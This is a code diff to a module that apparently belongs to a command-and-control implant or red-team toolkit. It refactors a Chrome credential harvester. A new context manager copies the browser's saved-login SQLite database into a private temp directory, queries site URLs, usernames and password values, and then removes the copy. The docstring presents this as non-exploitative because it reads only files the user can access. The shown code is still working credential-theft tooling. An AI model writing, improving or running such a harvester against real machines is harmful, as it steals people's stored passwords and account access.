@@ -2,10 +2,25 @@
 No exploitation — reads files the current user has access to."""
 
 import os
-import sys
-import sqlite3
 import shutil
+import sqlite3
+import sys
 import tempfile
+from collections.abc import Iterator
+from contextlib import contextmanager
+
+
+@contextmanager
+def _snapshot_db(db_path: str) -> Iterator[sqlite3.Connection]:
+    """Copy a SQLite DB into a private temp dir; close and remove it on exit."""
+    with tempfile.TemporaryDirectory(prefix="c2_credharvest_") as workdir:
+        copy_path = os.path.join(workdir, os.path.basename(db_path))
+        shutil.copy2(db_path, copy_path)
+        conn = sqlite3.connect(copy_path)
+        try:
+            yield conn
+        finally:
+            conn.close()
 
 
 def run(args: list[str]) -> str:
@@ -109,16 +124,10 @@ def harvest_chrome() -> str:
     for path in candidates:
         if os.path.isfile(path):
             try:
-                copy_path = os.path.join(tempfile.gettempdir(), "LoginData_copy")
-                shutil.copy2(path, copy_path)
-
-                conn = sqlite3.connect(copy_path)
-                cursor = conn.execute(
-                    "SELECT origin_url, username_value, password_value FROM logins"
-                )
-                rows = cursor.fetchall()
-                conn.close()
-                os.unlink(copy_path)
+                with _snapshot_db(path) as conn:
+                    rows = conn.execute(
+                        "SELECT origin_url, username_value, password_value FROM logins"
+                    ).fetchall()
 
                 lines = [f"Chrome DB: {path} ({len(rows)} entries)"]
                 for url, username, password_value in rows:
